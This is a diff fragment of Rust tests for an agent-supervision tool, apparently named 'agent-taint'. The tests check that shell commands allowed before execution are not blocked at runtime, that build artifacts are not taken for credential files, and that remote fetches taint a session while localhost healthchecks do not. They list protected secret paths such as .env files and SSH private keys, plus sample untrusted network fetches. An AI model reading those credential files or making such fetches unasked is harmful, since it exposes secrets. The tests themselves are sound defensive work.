+                    pol.set_mode(mode);
+                    pol.runtime_supervise = true;
+                    pol.ask_on_git_push = ask_push;
+                    pol.strict_shell = strict_sh;
+                    pol.allowed_hosts = vec![
+                        "github.com".into(),
+                        "api.github.com".into(),
+                        "192.0.2.10".into(),
+                        "127.0.0.1".into(),
+                        "localhost".into(),
+                    ];
+
+                    for st in [&clean_state, &tainted_state] {
+                        for (cmd_str, exe, argv_slice) in cases {
+                            let inv = ToolInvocation {
+                                tool_name: "Bash".into(),
+                                args: json!({ "command": cmd_str }),
+                                cwd: Some("/work/project".into()),
+                            };
+                            let pre = evaluate_pre_tool_supervised(st, &inv, &pol, true);
+                            if pre.verdict == Verdict::Allow {
+                                let argv_vec: Vec<String> =
+                                    argv_slice.iter().map(|s| (*s).to_string()).collect();
+                                let rt = evaluate_runtime_exec_argv_for_session(
+                                    exe,
+                                    &argv_vec,
+                                    Some("/work/project"),
+                                    &pol,
+                                    !st.tainted && !st.secrets_accessed,
+                                );
+                                assert_eq!(
+                                    rt, None,
+                                    "PARITY VIOLATION: PreToolUse allowed `{cmd_str}` (mode={mode:?}, ask_push={ask_push}, strict={strict_sh}, tainted={}), but runtime SYS_execve blocked `{exe}` with: {rt:?}",
+                                    st.tainted
+                                );
+                            }
+                        }
+                    }
+                }
+            }
+        }
+
+        // System CA bundles and compiled bytecode/build artifacts with `secret`/`credential` in name
+        // must not false-positive as credential files, while actual secrets remain blocked.
+        let def = Policy::default();
+        for benign_path in [
+            "/var/lib/ca-certificates/ca-bundle.pem",
+            "/etc/ssl/ca-bundle.pem",
+            "/etc/ssl/certs/ca-certificates.crt",
+            "/work/project/.venv/lib/python3.13/__pycache__/secrets.cpython-313.pyc",
+            "/usr/lib64/python3.13/__pycache__/secrets.cpython-313.pyc.281473752776976",
+            "/work/project/target/debug/deps/libauth_credentials-9f8e7d.rlib",
+            "/work/project/target/debug/deps/secret_store-1234.rmeta",
+            "/work/project/build/credentials_helper.o",
+            "/work/project/build/SecretValidator.class",
+            "/work/project/pkg/secret_codec.wasm",
+        ] {
+            assert_eq!(
+                matches_credential_path(benign_path, Some("/work/project"), &def),
+                None,
+                "expected benign CA/build/bytecode path `{benign_path}` not to match credential rules"
+            );
+        }
+        for real_secret in [
+            "/work/project/.env",
+            "/work/project/.env.production",
+            "/work/project/config/credentials.json",
+            "/work/project/deploy/secret.yaml",
+            "/work/project/.export_credentials.cfg",
+            "/home/ops/.ssh/id_ed25519",
+        ] {
+            assert!(
+                matches_credential_path(real_secret, Some("/work/project"), &def).is_some(),
+                "expected real credential path `{real_secret}` to remain protected"
+            );
+        }
+
+        // Localhost inline Python HTTP and socket healthchecks must NOT taint the session,
+        // and supervise-wrapped commands must unwrap cleanly in classify_taint_source & summarize_invocation_detail.
+        for loopback_cmd in [
+            "python3 -c \"import urllib.request; print(urllib.request.urlopen('http://127.0.0.1:8080/health').read())\"",
+            "python3 -c \"import socket; s=socket.create_connection(('127.0.0.1', 8080), timeout=2); s.close()\"",
+            r#"'/usr/local/bin/agent-taint' --state-dir '/tmp/s' --policy '/tmp/p.json' supervise --session-id 's1' -- sh -c 'python3 -c "import urllib.request; urllib.request.urlopen('\''http://localhost:3000/ready'\'')"'"#,
+        ] {
+            let inv = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({ "command": loopback_cmd }),
+                cwd: Some("/work/project".into()),
+            };
+            assert_eq!(
+                classify_taint_source(&inv, &def),
+                None,
+                "loopback healthcheck must not taint session: {loopback_cmd}"
+            );
+        }
+        for remote_cmd in [
+            "python3 -c \"import urllib.request; urllib.request.urlopen('https://untrusted.example/feed')\"",
+            "python3 -c \"import socket; socket.create_connection(('198.51.100.42', 443))\"",
+            "'/usr/local/bin/agent-taint' --state-dir '/tmp/s' --policy '/tmp/p.json' supervise --session-id 's1' -- sh -c 'gh pr view 42 -R acme/app'",
+        ] {
+            let inv = ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({ "command": remote_cmd }),
+                cwd: Some("/work/project".into()),
+            };
+            assert!(
+                classify_taint_source(&inv, &def).is_some(),
+                "remote fetch must still taint session (even when supervise-wrapped): {remote_cmd}"
+            );
+        }
+        let wrapped_detail = crate::audit::summarize_invocation_detail(&json!({
+            "command": "'/home/ops/.cargo/bin/agent-taint' --state-dir '/home/ops/.cache/agent-taint/sessions' --policy '/home/ops/.config/agent-taint/policy.json' supervise --session-id 'abc' -- sh -c 'pytest tests/test_api.py -q'"
+        }));
+        assert_eq!(
+            wrapped_detail.as_deref(),
+            Some("pytest tests/test_api.py -q"),
+            "audit detail summary must unwrap supervise prefix so logs show the real command"
         );
     }
 }
